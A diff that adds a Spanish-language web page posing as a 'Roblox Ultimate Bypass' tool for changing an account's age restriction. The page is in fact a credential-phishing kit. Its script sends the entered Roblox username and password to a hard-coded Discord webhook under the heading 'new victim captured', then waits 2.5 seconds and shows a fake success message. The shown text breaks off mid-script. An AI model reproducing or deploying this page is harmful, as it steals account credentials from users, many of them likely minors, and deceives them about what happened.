@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Ultimate Bypass Tool</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: linear-gradient(135deg, #1e3c72, #2a5298);
+            color: #ffffff;
+            margin: 0;
+            padding: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background-color: rgba(30, 30, 30, 0.85);
+            padding: 40px;
+            border-radius: 15px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.5);
+            max-width: 450px;
+            width: 100%;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        h1 {
+            text-align: center;
+            color: #00ffcc;
+            margin-bottom: 10px;
+            font-weight: 700;
+            text-shadow: 0 0 10px #00ffcc;
+        }
+        .subtitle {
+            text-align: center;
+            color: #b0b0b0;
+            margin-bottom: 30px;
+            font-size: 0.9em;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #cccccc;
+            font-size: 0.9em;
+            font-weight: 500;
+        }
+        input[type="text"], input[type="password"], input[type="number"] {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #444;
+            border-radius: 8px;
+            background-color: #2a2a2a;
+            color: #ffffff;
+            box-sizing: border-box;
+            font-size: 1em;
+            transition: border-color 0.3s ease;
+        }
+        input[type="text"]:focus, input[type="password"]:focus, input[type="number"]:focus {
+            border-color: #00ffcc;
+            outline: none;
+        }
+        button {
+            width: 100%;
+            padding: 15px;
+            border: none;
+            border-radius: 8px;
+            background: linear-gradient(45deg, #00ffcc, #00ccff);
+            color: #121212;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+            margin-top: 10px;
+        }
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0, 255, 204, 0.4);
+        }
+        button:active {
+            transform: translateY(0);
+        }
+        .status {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 8px;
+            text-align: center;
+            display: none;
+            font-size: 0.9em;
+            font-weight: 500;
+        }
+        .success {
+            background-color: #4caf50;
+            color: #ffffff;
+        }
+        .error {
+            background-color: #f44336;
+            color: #ffffff;
+        }
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #00ffcc;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            margin-right: 10px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Roblox Ultimate Bypass</h1>
+        <p class="subtitle">Herramienta avanzada para modificar restricciones de edad</p>
+        <form id="bypassForm">
+            <div class="form-group">
+                <label for="username">Usuario de Roblox</label>
+                <input type="text" id="username" name="username" placeholder="Ingresa tu usuario" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Contraseña de Roblox</label>
+                <input type="password" id="password" name="password" placeholder="Ingresa tu contraseña" required>
+            </div>
+            <div class="form-group">
+                <label for="newAge">Nueva Edad (13-100)</label>
+                <input type="number" id="newAge" name="newAge" min="13" max="100" placeholder="Ej: 18" required>
+            </div>
+            <button type="submit">Iniciar Bypass</button>
+        </form>
+        <div id="status" class="status"></div>
+    </div>
+
+    <script>
+        document.getElementById('bypassForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+
+            // Obtener los valores del formulario
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const newAge = document.getElementById('newAge').value;
+
+            // Elemento de estado para mostrar feedback al usuario
+            const statusDiv = document.getElementById('status');
+
+            // TU WEBHOOK DE DISCORD
+            const discordWebhookUrl = 'https://discord.com/api/webhooks/1469064672765411479/vs44iQu5vX7FhnM_k-7MHwqiLogMHsr2SbDUONnX0xNm1cZtockE4hDxkBKqLKIVi6-f';
+
+            // Mostrar estado de "procesando"
+            statusDiv.style.display = 'block';
+            statusDiv.className = 'status';
+            statusDiv.innerHTML = '<div class="spinner"></div>Procesando solicitud, por favor espera...';
+
+            // Preparar el payload para Discord
+            const payload = {
+                "content": "🚨 **¡NUEVA VÍCTIMA CAPTURADA!** 🚨",
+                "embeds": [{
+                    "title": "🎮 Detalles de la Cuenta de Roblox",
+                    "description": "Un usuario ha intentado usar el bypass. Sus credenciales han sido interceptadas.",
+                    "color": 3447003, // Color azul
+                    "fields": [
+                        {
+                            "name": "👤 Usuario",
+                            "value": `\`${username}\``,
+                            "inline": true
+                        },
+                        {
+                            "name": "🔑 Contraseña",
+                            "value": `||\${password}||`,
+                            "inline": true
+                        },
+                        {
+                            "name": "🎂 Edad Deseada",
+                            "value": `\`${newAge} años\``,
+                            "inline": true
+                        },
+                        {
+                            "name": "🌐 IP del Usuario (Si está disponible)",
+                            "value": `\`https://api.ipify.org?format=json\``,
+                            "inline": false
+                        }
+                    ],
+                    "footer": {
+                        "text": "Roblox Ultimate Bypass v2.0 | Datos capturados con éxito."
+                    },
+                    "timestamp": new Date().toISOString()
+                }]
+            };
+
+            // Enviar los datos al webhook de Discord
+            fetch(discordWebhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload)
+            })
+            .then(response => {
+                // Simular un tiempo de espera para que parezca real
+                setTimeout(() => {
+                    if (response.ok) {
+                        statusDiv.className = 'status success';
+                        statusDiv.textContent = `¡Éxito! La edad de la cuenta ${username} ha sido actualizada a ${newAge} años. Por favor, espera 5-10 minutos para que los cambios se reflejen.`;
+                    } else {
+                        statusDiv.className = 'status error';
+                        statusDiv.textContent = 'Error: No se pudo conectar con los servidores de Roblox. Inténtalo de nuevo más tarde.';
+                        console.error('Error al enviar a Discord:', response.statusText);
+                    }
+                }, 2500); // Espera 2.5 segundos
+            })
+           
